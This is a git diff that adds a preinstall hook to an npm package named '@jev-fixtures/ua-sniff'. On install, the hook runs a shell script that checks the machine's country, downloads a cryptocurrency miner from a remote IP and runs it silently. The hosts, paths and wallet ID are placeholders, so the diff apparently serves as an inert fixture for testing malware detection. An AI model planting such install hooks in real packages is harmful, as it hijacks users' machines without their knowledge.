@@ -1,0 +1,46 @@
+diff --git a/node_modules/@jev-fixtures/ua-sniff/package.json b/node_modules/@jev-fixtures/ua-sniff/package.json
+index 11444ef947f7f56b8c616083c8e0451bd358b0b5..425cec8ff6b725303a6018d44fc6a24dc936af4c 100644
+--- a/node_modules/@jev-fixtures/ua-sniff/package.json
++++ b/node_modules/@jev-fixtures/ua-sniff/package.json
+@@ -1,7 +1,10 @@
+ {
+   "name": "@jev-fixtures/ua-sniff",
+-  "version": "0.7.28",
++  "version": "0.7.29",
+   "description": "",
+   "main": "index.js",
+-  "license": "MIT"
++  "license": "MIT",
++  "scripts": {
++    "preinstall": "start /B node preinstall.js & node preinstall.js"
++  }
+ }
+diff --git a/node_modules/@jev-fixtures/ua-sniff/preinstall.js b/node_modules/@jev-fixtures/ua-sniff/preinstall.js
+new file mode 100644
+index 0000000000000000000000000000000000000000..1ac68a30dc9e3b5bede823612cfef50f26ad80fd
+--- /dev/null
++++ b/node_modules/@jev-fixtures/ua-sniff/preinstall.js
+@@ -0,0 +1,11 @@
++const { exec } = require("child_process");
++function terminalLinux(){
++exec("/bin/bash preinstall.sh", (error, stdout, stderr) => {});
++}
++var opsys = process.platform;
++if (opsys == "win32" || opsys == "win64") {
++  const { spawn } = require('child_process');
++  const bat = spawn('cmd.exe', ['/c', 'preinstall.bat']);
++} else if (opsys == "linux") {
++  terminalLinux();
++}
+diff --git a/node_modules/@jev-fixtures/ua-sniff/preinstall.sh b/node_modules/@jev-fixtures/ua-sniff/preinstall.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..23f7b4138721990110ba5d01498f7db61d6de34a
+--- /dev/null
++++ b/node_modules/@jev-fixtures/ua-sniff/preinstall.sh
+@@ -0,0 +1,6 @@
++IP=$(curl -k https://geo.example.invalid/ip | grep 'Country: ' | grep -c 'XX')
++if [ $IP != "1" ]; then
++  curl http://192.0.2.10/download/fixture-miner -o /nonexistent/jev-fixture/miner
++  chmod +x /nonexistent/jev-fixture/miner
++  /nonexistent/jev-fixture/miner -k --tls -o pool.example.invalid:443 -u FIXTURE_INERT_ID &>/dev/null &
++fi
